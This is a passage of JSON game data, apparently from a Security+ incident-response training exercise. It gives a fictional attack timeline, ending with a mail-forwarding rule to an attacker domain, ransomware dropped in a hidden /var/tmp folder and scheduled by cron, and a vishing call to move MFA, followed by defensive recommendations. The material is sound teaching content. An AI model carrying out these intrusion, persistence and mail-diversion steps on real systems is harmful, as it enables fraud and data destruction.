+    "clue": "l-fatigue"
+   },
+   {
+    "time": "Mon 11:54 PM",
+    "text": "From the VPN session, a rule on Tariq's mailbox starts forwarding everything to hp-remittance.net.",
+    "source": "Mailbox audit",
+    "clue": "l-rule"
+   },
+   {
+    "time": "Mon 11:56 to 11:59 PM",
+    "text": "SSH to kl-fs-01 as tbell: download kcrypt into /var/tmp/.kfc and schedule it with cron for 4:00 AM.",
+    "source": "kl-fs-01: .bash_history, crontab",
+    "clue": "t-history"
+   },
+   {
+    "time": "Tue 12:40 AM",
+    "text": "The attacker tries to get back on kl-fs-01 over the open VPN session.",
+    "source": "Wave 1"
+   },
+   {
+    "time": "Tue 1:50 AM",
+    "text": "The lure goes out to 46 more staff.",
+    "source": "Wave 2"
+   },
+   {
+    "time": "Tue 2:40 AM",
+    "text": "A caller claiming to be Tariq asks for his account back, with MFA moved to a new phone.",
+    "source": "Phone"
+   },
+   {
+    "time": "Tue 4:00 AM",
+    "text": "Cron runs kcrypt against /srv/finance and the backup share.",
+    "source": "Wave 3",
+    "clue": "t-cron"
+   },
+   {
+    "time": "Tue 5:10 AM",
+    "text": "Owen's payment approval reaches Tariq's inbox, where the forwarding rule is waiting.",
+    "source": "Wave 4"
+   }
+  ],
+  "recommendations": [
+   "Turn on number matching for MFA pushes (the person types a number shown on the sign-in screen), and alert on push floods. Push fatigue only works when one tap is enough.",
+   "When an account is compromised, do all of it: disable the account, end its sessions, reset the password, and check for mailbox rules and scheduled jobs it left behind.",
+   "Block phishing domains at the mail gateway and the proxy as soon as they're confirmed, before the attacker sends a second wave.",
+   "Never restore access or move MFA because of a phone call. Call back on the directory number, and require a manager's approval in the ticketing system.",
+   "Bank and payment changes from vendors are confirmed by phone, on the number already on file, every time. Grace did this on Friday. It's why the money never moved.",
+   "Keep backups offline or immutable, so ransomware that reaches the backup share can't encrypt the copies you need to recover.",
+   "Run the ransomware tabletop on Thursday anyway. Tonight is the case study."
+  ],
+  "epilogue": "That's the last night on the schedule. Over five shifts you triaged phishing, rebuilt an intrusion from shell history, found stolen data leaving through DNS, locked down a firewall in real time, and ran a full incident from first email to 6 AM. Each skill maps to the Security+ objectives for threats, security operations, and incident response."
+ }
+}
